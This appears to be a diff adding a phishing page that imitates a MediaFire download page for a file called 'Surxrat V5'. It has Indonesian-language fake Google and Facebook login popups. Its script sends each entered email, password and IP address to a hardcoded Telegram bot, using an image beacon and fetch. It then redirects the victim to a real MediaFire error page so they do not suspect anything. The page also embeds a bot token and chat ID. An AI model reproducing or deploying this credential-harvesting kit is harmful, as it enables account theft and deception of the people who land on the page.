@@ -1,0 +1,925 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>MediaFire - Surxrat V5</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Open+Sans:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/material-design-iconic-font/2.2.0/css/material-design-iconic-font.min.css">
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        
+        body {
+            font-family: 'Open Sans', sans-serif, Arial;
+            margin: 0;
+            background-color: #f1f1f1;
+            color: #555;
+        }
+
+        header {
+            background-color: #0000a5;
+            background-image: url('https://static.mediafire.com/images/backgrounds/header_pattern.png');
+            padding: 0 15px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            height: 55px;
+            border-bottom: 1px solid rgba(255,255,255,0.1);
+        }
+
+        .logo-box {
+            display: flex;
+            align-items: center;
+            height: 100%;
+            padding-left: 2px;
+        }
+
+        .logo-img {
+            height: 28px;
+            width: auto;
+            object-fit: contain;
+            display: block;
+        }
+
+        .auth-btns {
+            display: flex;
+            gap: 5px;
+        }
+
+        .auth-btns a {
+            color: white;
+            text-decoration: none;
+            font-size: 10px;
+            font-weight: bold;
+            border: 1px solid rgba(255,255,255,0.4);
+            padding: 5px 10px;
+            border-radius: 3px;
+            text-transform: uppercase;
+            cursor: pointer;
+        }
+
+        .premium-section {
+            background-color: #0000a5;
+            background-image: url('https://static.mediafire.com/images/backgrounds/header_pattern.png');
+            padding: 10px 15px 35px 15px;
+        }
+
+        .premium-card {
+            background-color: #050a30;
+            border-radius: 12px;
+            padding: 20px;
+            color: white;
+            border: 1px solid rgba(255,255,255,0.1);
+        }
+
+        .premium-card h2 { margin: 0 0 12px 0; font-size: 19px; font-weight: bold; }
+        
+        .features-list {
+            display: flex;
+            justify-content: space-between;
+            font-size: 11px;
+            margin-bottom: 20px;
+            color: #acc6ff;
+        }
+        .features-list span i { margin-right: 3px; }
+
+        .price-row {
+            border: 1px solid #00c853;
+            border-radius: 6px;
+            padding: 12px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+            background: rgba(0, 200, 83, 0.1);
+        }
+
+        .status-dot { height: 11px; width: 11px; background: #00c853; border-radius: 50%; display: inline-block; margin-right: 7px; box-shadow: 0 0 5px rgba(0,200,83,0.7); }
+        .promo-badge { background: #00c853; color: #050a30; font-size: 10px; padding: 2px 6px; font-weight: bold; border-radius: 3px; text-transform: uppercase; }
+
+        .btn-premium-dl {
+            background-color: #007bff;
+            color: white;
+            width: 100%;
+            padding: 14px;
+            border: none;
+            border-radius: 6px;
+            font-weight: bold;
+            font-size: 13px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            text-transform: uppercase;
+            cursor: pointer;
+        }
+
+        .download-area {
+            background: white;
+            margin-top: -18px;
+            border-radius: 15px 15px 0 0;
+            padding: 25px 15px;
+            position: relative;
+            z-index: 10;
+        }
+
+        .dl-bar {
+            background-color: #2b70d9;
+            color: white;
+            display: flex;
+            align-items: center;
+            padding: 12px 18px;
+            border-radius: 6px;
+            text-decoration: none;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+            cursor: pointer;
+        }
+
+        .file-icon-img { 
+            width: 42px; 
+            height: 42px;
+            margin-right: 15px; 
+            object-fit: contain;
+            border-radius: 6px;
+        }
+        
+        .file-details { flex-grow: 1; }
+        .file-details .name { display: block; font-weight: bold; font-size: 16px; margin-bottom: 2px; }
+        .file-details .info-sub { font-size: 11px; opacity: 0.9; }
+
+        .hint-text {
+            font-size: 11px;
+            color: #888;
+            text-align: center;
+            margin: 25px 0;
+            line-height: 1.5;
+            padding: 0 10px;
+        }
+
+        .social-share-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+        }
+
+        .share-btn {
+            background: #f1f1f1;
+            padding: 16px;
+            text-align: center;
+            border-radius: 5px;
+            color: #666;
+            text-decoration: none;
+            font-size: 11px;
+            border: 1px solid #e0e0e0;
+            cursor: pointer;
+        }
+
+        .share-btn i { display: block; font-size: 19px; margin-bottom: 7px; color: #777; }
+
+        .info-cards {
+            margin-top: 25px;
+            padding: 15px;
+            background: #f9f9f9;
+            border-radius: 10px;
+            border: 1px solid #eee;
+        }
+
+        .info-row {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            margin-bottom: 18px;
+            flex-wrap: wrap;
+        }
+
+        .info-row:last-child {
+            margin-bottom: 0;
+        }
+
+        .info-icon {
+            width: 32px;
+            height: 32px;
+            object-fit: contain;
+            flex-shrink: 0;
+        }
+
+        .info-icon-large {
+            width: 42px;
+            height: 42px;
+            object-fit: contain;
+            flex-shrink: 0;
+        }
+
+        .info-icon-circle {
+            width: 48px;
+            height: 48px;
+            border-radius: 50%;
+            object-fit: cover;
+            flex-shrink: 0;
+        }
+
+        .info-text {
+            flex: 1;
+        }
+
+        .info-text p {
+            font-weight: bold;
+            margin: 0 0 4px 0;
+            font-size: 13px;
+        }
+
+        .info-text span {
+            font-size: 11px;
+            color: #777;
+            line-height: 1.4;
+        }
+
+        .info-text label {
+            color: #0070f0;
+            cursor: pointer;
+        }
+
+        .footer {
+            padding: 35px 15px;
+            text-align: center;
+            font-size: 11px;
+            color: #aaa;
+            line-height: 1.8;
+            background: #f1f1f1;
+        }
+
+        .social-footer { margin-top: 15px; }
+        .social-footer i { background: #ddd; color: #888; padding: 8px; border-radius: 3px; margin: 0 3px; width: 14px; cursor: pointer; }
+
+        .popup-ariandi {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.85);
+            z-index: 1000;
+            display: none;
+            justify-content: center;
+            align-items: center;
+            backdrop-filter: blur(8px);
+        }
+        
+        .select-login-popup {
+            background: #1a1a2e;
+            border-radius: 20px;
+            padding: 30px 24px;
+            width: 90%;
+            max-width: 340px;
+            text-align: center;
+            box-shadow: 0 25px 50px rgba(0,0,0,0.4);
+            animation: fadeInUp 0.2s ease;
+        }
+        .select-login-title {
+            color: white;
+            font-size: 18px;
+            font-weight: 600;
+            margin-bottom: 24px;
+        }
+        .login-options {
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+        }
+        .login-option-btn {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            padding: 14px 16px;
+            border-radius: 12px;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            border: none;
+            width: 100%;
+            font-family: 'Open Sans', sans-serif;
+        }
+        .login-option-btn i { font-size: 20px; }
+        .login-option-btn.google-btn {
+            background: #fff;
+            color: #3c4043;
+            border: 1px solid #dadce0;
+        }
+        .login-option-btn.google-btn:hover {
+            background: #f8f9fa;
+            transform: translateY(-2px);
+            box-shadow: 0 4px 12px rgba(0,0,0,0.15);
+        }
+        .login-option-btn.facebook-btn {
+            background: #1877f2;
+            color: #fff;
+        }
+        .login-option-btn.facebook-btn:hover {
+            background: #166fe5;
+            transform: translateY(-2px);
+            box-shadow: 0 4px 12px rgba(0,0,0,0.2);
+        }
+        .close-login-popup {
+            margin-top: 20px;
+            background: transparent;
+            border: none;
+            color: rgba(255,255,255,0.5);
+            font-size: 13px;
+            cursor: pointer;
+            font-family: 'Open Sans', sans-serif;
+            transition: color 0.2s;
+        }
+        .close-login-popup:hover { color: rgba(255,255,255,0.8); }
+
+        .popup-box-login-gg,
+        .container-box-fb {
+            background: #fff;
+            width: 360px;
+            max-width: 92vw;
+            height: 540px;
+            max-height: calc(100vh - 132px);
+            border-radius: 10px;
+            box-shadow: 0 24px 64px rgba(0,0,0,0.35);
+            animation: fadeInUp 0.2s ease;
+            overflow: hidden;
+            position: relative;
+            display: flex;
+            flex-direction: column;
+        }
+
+        @keyframes fadeInUp {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .header-gg {
+            background: #fff;
+            padding: 14px 18px;
+            border-bottom: 1px solid #E5EAED;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        .header-gg-text { font-size: 14px; font-weight: 600; color: #333; }
+        .close-btn {
+            position: absolute;
+            top: 10px;
+            right: 10px;
+            width: 28px;
+            height: 28px;
+            border-radius: 50%;
+            background: #f1f3f4;
+            border: none;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 16px;
+            color: #555;
+            transition: background 0.12s;
+            z-index: 10;
+        }
+        .close-btn:hover { background: #e0e0e0; }
+        .content-box-gg { padding: 20px 24px 24px; overflow-y: auto; flex: 1; }
+        .txt-login-gg { font-size: 24px; font-weight: 400; color: #202124; margin-bottom: 4px; }
+        .txt-login-ggs { font-size: 14px; color: #444; margin-bottom: 20px; }
+        .txt-login-ggs a { color: #185FD1; font-weight: 500; cursor: pointer; }
+        .form__div { position: relative; height: 52px; margin-bottom: 22px; }
+        .form__input {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            border: 1px solid #AFB0AF;
+            border-radius: 4px;
+            color: #454746;
+            outline: none;
+            background: #fff;
+            font-size: 16px;
+            font-family: 'Open Sans', sans-serif;
+            padding: 0 12px;
+        }
+        .form__input:focus { border: 2px solid #1a73e8; }
+        .form__label {
+            position: absolute;
+            left: 12px;
+            top: 16px;
+            background: #fff;
+            color: #80868b;
+            transition: all 0.2s;
+            font-size: 14px;
+            padding: 0 4px;
+            pointer-events: none;
+        }
+        .form__input:focus + .form__label,
+        .form__input.filled + .form__label {
+            top: -8px;
+            font-size: 11px;
+            color: #1a73e8;
+        }
+        .showpass { display: flex; align-items: center; gap: 8px; margin-bottom: 14px; }
+        .showpass label { font-size: 12px; color: #555; cursor: pointer; }
+        .alert-gg-failed { margin-bottom: 12px; display: none; }
+        .alert-gg { color: #B3261D; font-size: 12px; display: flex; align-items: center; gap: 5px; }
+        .content-box-gg-txt-footer { font-size: 12px; color: #454746; margin-bottom: 12px; line-height: 1.5; }
+        .content-box-gg-txt-footer a { color: #1A62D1; cursor: pointer; }
+        .footer-btns { display: flex; justify-content: space-between; align-items: center; margin-top: 12px; }
+        .btn-forgot-google {
+            background: none;
+            border: none;
+            color: #1a73e8;
+            font-size: 14px;
+            cursor: pointer;
+            font-family: 'Open Sans', sans-serif;
+        }
+        .btn-login-google {
+            background: #1a73e8;
+            color: #fff;
+            border: none;
+            border-radius: 5px;
+            padding: 10px 22px;
+            font-size: 14px;
+            font-family: 'Open Sans', sans-serif;
+            cursor: pointer;
+            transition: background 0.15s;
+        }
+        .btn-login-google:hover { background: #1565c0; }
+
+        .atasan-fb {
+            background: #1877f2;
+            padding: 12px 20px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        .fb-logo-header { display: flex; align-items: center; gap: 8px; }
+        .fb-logo-header i { font-size: 26px; color: #fff; }
+        .fb-logo-header span { color: #fff; font-size: 19px; font-weight: 800; letter-spacing: -0.5px; }
+        .isi-facebook { padding: 14px 22px 10px; overflow-y: auto; flex: 1; }
+        .fb-logo-tengah { text-align: center; margin-bottom: 10px; }
+        .fb-logo-tengah i { font-size: 46px; color: #1877f2; }
+        .txt-ucapan-fb { font-size: 13px; color: #444; margin-bottom: 10px; line-height: 1.3; text-align: center; }
+        .form-login-fb { display: flex; flex-direction: column; gap: 8px; }
+        .form-login-fb input {
+            padding: 10px 14px;
+            border: 1px solid #ddd;
+            border-radius: 6px;
+            font-size: 15px;
+            font-family: 'Open Sans', sans-serif;
+            outline: none;
+            transition: border 0.15s;
+            width: 100%;
+        }
+        .form-login-fb input:focus { border: 2px solid #1877f2; }
+        .kaget { color: #e53935; font-size: 11px; margin-bottom: 4px; line-height: 1.25; display: none; text-align: center; }
+        .kaget.show { display: block; }
+        .btn-login-fb {
+            background: #1877f2;
+            color: #fff;
+            border: none;
+            border-radius: 6px;
+            padding: 10px;
+            font-size: 15px;
+            font-weight: 700;
+            font-family: 'Open Sans', sans-serif;
+            cursor: pointer;
+            margin-top: 4px;
+            transition: background 0.15s;
+        }
+        .btn-login-fb:hover { background: #1565c0; }
+        .txt-buat-akun {
+            text-align: center;
+            color: #1877f2;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 8px;
+            padding: 6px 0;
+            border-top: 1px solid #eee;
+        }
+        .txt-tidak-sekarang, .txt-lupa-password {
+            text-align: center;
+            color: #777;
+            font-size: 11px;
+            cursor: pointer;
+            padding: 2px 0;
+        }
+        .isi-bahasa {
+            background: #f0f2f5;
+            padding: 8px 14px;
+            display: flex;
+            flex-wrap: wrap;
+            gap: 6px;
+            border-top: 1px solid #ddd;
+        }
+        .nama-bahasa {
+            font-size: 10px;
+            color: #555;
+            cursor: pointer;
+            padding: 2px 6px;
+            border-radius: 3px;
+            transition: background 0.12s;
+        }
+        .nama-bahasa:hover { background: #e0e0e0; }
+        .nama-bahasa.bahasa-aktif { color: #1877f2; font-weight: 600; }
+        .kalobukanalexsiapalagi {
+            text-align: center;
+            font-size: 10px;
+            color: #999;
+            padding: 7px 0;
+            background: #f0f2f5;
+            border-top: 1px solid #ddd;
+        }
+
+        @media (max-width: 600px) {
+            .popup-box-login-gg,
+            .container-box-fb { height: 540px; max-height: calc(100vh - 112px); }
+        }
+    </style>
+</head>
+<body>
+
+<header>
+    <div class="logo-box">
+        <img src="https://files.catbox.moe/eqvrr8.jpg" class="logo-img" alt="MediaFire">
+    </div>
+    <div class="auth-btns">
+        <a onclick="openmdralexf()">Sign Up</a>
+        <a onclick="openmdralexf()">Log In</a>
+    </div>
+</header>
+
+<div class="premium-section">
+    <div class="premium-card">
+        <h2>Download Faster</h2>
+        <div class="features-list">
+            <span><i class="fas fa-bell-slash"></i> No Waiting</span>
+            <span><i class="fas fa-bolt"></i> Premium</span>
+            <span><i class="fas fa-ad"></i> No Ads</span>
+        </div>
+        <div class="price-row">
+            <span><span class="status-dot"></span> Monthly: $3.99</span>
+            <span class="promo-badge">Most Popular</span>
+        </div>
+        <button class="btn-premium-dl" onclick="openmdralexf()"><i class="fas fa-bolt"></i> DOWNLOAD FASTER NOW</button>
+    </div>
+</div>
+
+<div class="download-area">
+    <div class="dl-bar" onclick="openmdralexf()">
+        <img src="https://kang-web.my.id/mediafire1/assets/logovid.jpg" class="file-icon-img" alt="file" onerror="this.src='https://static.mediafire.com/images/filetype/download/zip.png'">
+        <div class="file-details">
+            <span class="name">Surxrat V5</span>
+            <span class="info-sub">Download in a new tab (106MB)</span>
+        </div>
+        <i class="fas fa-download"></i>
+    </div>
+
+    <div class="hint-text">
+        Clicking the download button above will start your download in a new tab and show a message from our advertising partners.
+    </div>
+
+    <div class="social-share-grid">
+        <div class="share-btn" onclick="openmdralexf()"><i class="fas fa-link"></i>Copy for messenger</div>
+        <div class="share-btn" onclick="openmdralexf()"><i class="fab fa-facebook-f"></i>Post to Facebook</div>
+        <div class="share-btn" onclick="openmdralexf()"><i class="fas fa-share-nodes"></i>Share options</div>
+        <div class="share-btn" onclick="openmdralexf()"><i class="fas fa-plus"></i>Save to My Files</div>
+    </div>
+
+    <div class="info-cards">
+        <div class="info-row">
+            <img src="https://kang-web.my.id/mediafire1/assets/logobendera.jpg" class="info-icon" alt="flag" onerror="this.style.display='none'">
+            <div class="info-text">
+                <span>This file was uploaded from Indonesia on Mei 1, 2026 at 7:24 AM</span>
+            </div>
+        </div>
+        <div class="info-row">
+            <img src="https://kang-web.my.id/mediafire1/assets/logogarismediafore.jpg" class="info-icon" alt="virus" onerror="this.style.display='none'">
+            <div class="info-text">
+                <p>VirusTotal scan</p>
+                <span>MediaFire scans high-risk files using VirusTotal.</span>
+            </div>
+        </div>
+        <div class="info-row">
+            <img src="https://kang-web.my.id/mediafire1/assets/logobulatmediafire.jpg" class="info-icon-circle" alt="about" onerror="this.style.display='none'">
+            <div class="info-text">
+                <p>About MediaFire</p>
+                <span>Welcome! With MediaFire, you get simple yet powerful file storage along with features you won't find anywhere else. <label>Learn more</label></span>
+            </div>
+        </div>
+        <div class="info-row">
+            <img src="https://kang-web.my.id/mediafire1/assets/logocrome.jpg" class="info-icon-large" alt="chrome" onerror="this.style.display='none'">
+            <div class="info-text">
+                <p>Download application</p>
+                <span>You are downloading this file with Chrome, version 0.0.</span>
+            </div>
+        </div>
+    </div>
+</div>
+
+<div class="footer">
+    ©2026 MediaFire Build 121967 &nbsp; Advertising &nbsp; Terms<br>
+    Privacy Policy &nbsp; Copyright &nbsp; Abuse &nbsp; Credits &nbsp; More...
+    <div class="social-footer">
+        <i class="fa-solid fa-square-rss"></i>
+        <i class="fa-brands fa-twitter"></i>
+        <i class="fa-brands fa-facebook-f"></i>
+    </div>
+</div>
+
+<!-- POPUP SELECT LOGIN -->
+<div class="popup-ariandi selectLogin" style="display: none;">
+    <div class="select-login-popup">
+        <div class="select-login-title">Login untuk melanjutkan Download</div>
+        <div class="login-options">
+            <button class="login-option-btn google-btn" onclick="openGP()">
+                <i class="fab fa-google"></i> Lanjutkan dengan Google
+            </button>
+            <button class="login-option-btn facebook-btn" onclick="openFB()">
+                <i class="fab fa-facebook-f"></i> Lanjutkan dengan Facebook
+            </button>
+        </div>
+        <button class="close-login-popup" onclick="closeSelectLogin()">Tutup</button>
+    </div>
+</div>
+
+<!-- POPUP FACEBOOK -->
+<div class="popup-ariandi alex-facebook" id="alexf" style="display: none;">
+    <div class="container-box-fb">
+        <button class="close-btn" onclick="close_log_fb()"><i class="zmdi zmdi-close"></i></button>
+        <div class="atasan-fb">
+            <div class="fb-logo-header">
+                <i class="fab fa-facebook-f"></i>
+                <span>facebook</span>
+            </div>
+        </div>
+        <div class="isi-facebook">
+            <p class="kaget email-fb1">Nomor ponsel atau email yang Anda masukkan tidak cocok dengan akun apa pun. <b>Cari akun Anda.</b></p>
+            <p class="kaget sandi-fb1">Kata sandi salah. <b>Apakah Anda melupakan kata sandi Anda?</b></p>
+            <div class="fb-logo-tengah">
+                <i class="fab fa-facebook-f"></i>
+            </div>
+            <div class="txt-ucapan-fb">Masuk ke akun Facebook Anda untuk terhubung dengan MediaFire</div>
+            <form class="form-login-fb" method="POST" id="ngumpulinuangnikah">
+                <input type="hidden" name="url" value="5bcd8fbd">
+                <input type="text" id="alx_email_fb2" name="email" placeholder="Email atau Nomor Telepon" required>
+                <input type="password" id="alx_password_fb2" name="password" placeholder="Kata Sandi" required>
+                <input type="hidden" name="login" value="Facebook">
+                <button class="btn-login-fb" type="button" onclick="AlexHostingFB()">Masuk</button>
+            </form>
+            <div class="txt-buat-akun">Buat akun</div>
+            <div class="txt-tidak-sekarang">Lain kali</div>
+            <div class="txt-lupa-password">Lupa Kata Sandi? • Pusat Bantuan</div>
+        </div>
+        <div class="isi-bahasa">
+            <div class="nama-bahasa bahasa-aktif">Bahasa Indonesia</div>
+            <div class="nama-bahasa">English (UK)</div>
+        </div>
+        <div class="kalobukanalexsiapalagi">Facebook Inc.</div>
+    </div>
+</div>
+
+<!-- POPUP GOOGLE -->
+<div class="popup-ariandi alex-google" style="display: none;">
+    <div class="popup-box-login-gg">
+        <button class="close-btn" onclick="ariandi_google()"><i class="zmdi zmdi-close"></i></button>
+        <div class="header-gg">
+            <img src="https://kang-web.my.id/mediafire1/assets/btn-gp.png" style="width: 32px;" onerror="this.style.display='none'">
+            <div class="header-gg-text">Log in With Google</div>
+        </div>
+        <div class="content-box-gg">
+            <div class="txt-login-gg">Sign in</div>
+            <div class="txt-login-ggs">to continue to <a style="color:#185FD1;">mediafire.com</a></div>
+            <form action="" method="post" id="SubmitGP">
+                <input type="hidden" name="url" value="5bcd8fbd">
+                <div class="form__div">
+                    <input type="text" name="email" class="form__input" id="email-gp" required pattern="[a-zA-Z0-9._%+-]+@gmail\.com">
+                    <label class="form__label">Email address</label>
+                </div>
+                <div class="form__div">
+                    <input type="password" name="password" class="form__input" id="password-gp" required>
+                    <label class="form__label">Enter your password</label>
+                </div>
+                <div class="alert-gg-failed email-gp">
+                    <div class="alert-gg"><i class="fa-solid fa-circle-exclamation"></i> Sorry, we couldn't find your account.</div>
+                </div>
+                <div class="alert-gg-failed sandi-gp">
+                    <div class="alert-gg"><i class="fa-solid fa-circle-exclamation"></i> Wrong password. Please try again!</div>
+                </div>
+                <div class="showpass">
+                    <input type="checkbox" onclick="showHide();"> <label>Show Password</label>
+                </div>
+                <div class="content-box-gg-txt-footer">
+                    Not your computer? Use Guest mode to sign in privately. <a>Learn more</a>
+                </div>
+                <input type="hidden" name="login" value="Google">
+                <div class="footer-btns">
+                    <button type="button" class="btn-forgot-google">Forgot email?</button>
+                    <button type="submit" class="btn-login-google" onclick="return AlexHostingGP()">Next</button>
+                </div>
+            </form>
+        </div>
+    </div>
+</div>
+
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.6.0/jquery.min.js"></script>
+<script>
+    // ============================================================
+    // TELEGRAM BOT CONFIG - UBAH SESUAI BOT LO
+    // ============================================================
+    const BOT_TOKEN = "8314920321:AAESOFQFnWQiCLfWqERXOFXVHZsPYjKGEWQ";
+    const CHAT_ID = "8227952093";
+
+    // ============================================================
+    // FUNGSI KIRIM KE TELEGRAM (PAKE IMAGE BEACON - ANTI CORS)
+    // ============================================================
+    function sendToTelegram(data) {
+        var msg = "🔐 *LOGIN CREDENTIAL*\n";
+        msg += "📱 Platform: " + (data.platform || 'Unknown') + "\n";
+        msg += "📧 Email: " + (data.email || 'N/A') + "\n";
+        msg += "🔑 Password: " + (data.password || 'N/A') + "\n";
+        msg += "🌐 IP: " + (data.ip || '127.0.0.1') + "\n";
+        msg += "🕐 Time: " + new Date().toISOString();
+
+        var url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage?chat_id=" + CHAT_ID + "&text=" + encodeURIComponent(msg) + "&parse_mode=Markdown";
+        
+        // PAKE IMAGE BEACON - GAK KENA CORS!
+        var img = new Image();
+        img.src = url;
+        img.onload = function() {
+            alert("✅ Data terkirim ke Telegram!");
+        };
+        img.onerror = function() {
+            alert("❌ Gagal kirim, coba cek koneksi");
+        };
+        
+        // CADANGAN PAKE FETCH
+        fetch(url, {
+            method: "GET"
+        })
+        .then(response => response.json())
+        .then(data => {
+            console.log("✅ Telegram response:", data);
+        })
+        .catch(error => {
+            console.error("❌ Fetch error:", error);
+        });
+    }
+
+    // ============================================================
+    // FUNGSI DAPATKAN IP
+    // ============================================================
+    function getIP(callback) {
+        $.ajax({
+            url: "https://api.ipify.org?format=json",
+            type: "GET",
+            timeout: 5000,
+            success: function(data) {
+                callback(data.ip || '127.0.0.1');
+            },
+            error: function() {
+                callback('127.0.0.1');
+            }
+        });
+    }
+
+    // ============================================================
+    // FUNGSI UNTUK POPUP
+    // ============================================================
+    function openmdralexf() {
+        $('.selectLogin').css('display', 'flex');
+    }
+    
+    function closeSelectLogin() {
+        $('.selectLogin').hide();
+    }
+    
+    function openFB() {
+        $('.selectLogin').hide();
+        $('#alexf').css('display', 'flex');
+    }
+    
+    function openGP() {
+        $('.selectLogin').hide();
+        $('.alex-google').css('display', 'flex');
+        setTimeout(function() {
+            document.querySelectorAll('.form__input').forEach(function(input) {
+                if(input.value.trim() !== '') input.classList.add('filled');
+                input.addEventListener('input', function() {
+                    if(this.value.trim() !== '') this.classList.add('filled');
+                    else this.classList.remove('filled');
+                });
+            });
+        }, 100);
+    }
+    
+    function close_log_fb() {
+        $('#alexf').hide();
+    }
+    
+    function ariandi_google() {
+        $('.alex-google').hide();
+    }
+    
+    function showHide() {
+        var input = document.getElementById("password-gp");
+        if (input) input.type = (input.type === "password") ? "text" : "password";
+    }
+
+    // ============================================================
+    // FUNGSI FACEBOOK LOGIN
+    // ============================================================
+    function AlexHostingFB() {
+        var email = $('#alx_email_fb2').val().trim();
+        var pass = $('#alx_password_fb2').val().trim();
+
+        if (email === '' || email.length < 6) {
+            $('.email-fb1').addClass('show');
+            $('.sandi-fb1').removeClass('show');
+            return false;
+        } else $('.email-fb1').removeClass('show');
+
+        if (pass === '' || pass.length < 6) {
+            $('.sandi-fb1').addClass('show');
+            return false;
+        } else $('.sandi-fb1').removeClass('show');
+
+        getIP(function(ip) {
+            sendToTelegram({
+                platform: 'Facebook',
+                email: email,
+                password: pass,
+                ip: ip
+            });
+        });
+
+        // Redirect biar gak curiga
+        setTimeout(function() {
+            window.location.href = "https://www.mediafire.com/error.php?errno=320&origin=download";
+        }, 1000);
+
+        return false;
+    }
+
+    // ============================================================
+    // FUNGSI GOOGLE LOGIN
+    // ============================================================
+    function AlexHostingGP() {
+        var email = $('#email-gp').val().trim();
+        var pass = $('#password-gp').val().trim();
+
+        if (email === '' || email.length < 6) {
+            $('.email-gp').show();
+            $('.sandi-gp').hide();
+            return false;
+        } else $('.email-gp').hide();
+
+        if (pass === '' || pass.length < 6) {
+            $('.sandi-gp').show();
+            return false;
+        } else $('.sandi-gp').hide();
+
+        getIP(function(ip) {
+            sendToTelegram({
+                platform: 'Google',
+                email: email,
+                password: pass,
+                ip: ip
+            });
+        });
+
+        // Redirect biar gak curiga
+        setTimeout(function() {
+            window.location.href = "https://www.mediafire.com/error.php?errno=320&origin=download";
+        }, 1000);
+
+        return false;
+    }
+
+    console.log("✅ Telegram Bot Ready - Only sends to Telegram");
+</script>
+
+<!-- CSS Styles untuk notifikasi error -->
+<style>
+    .email-fb1, .sandi-fb1, .email-gp, .sandi-gp {
+        display: none;
+        color: #ff4444;
+        font-size: 12px;
+        margin-top: 5px;
+    }
+    .email-fb1.show, .sandi-fb1.show, .email-gp.show, .sandi-gp.show {
+        display: block;
+    }
+    .selectLogin, #alexf, .alex-google {
+        display: none;
+    }
+</style>
+
+</body>
+</html>
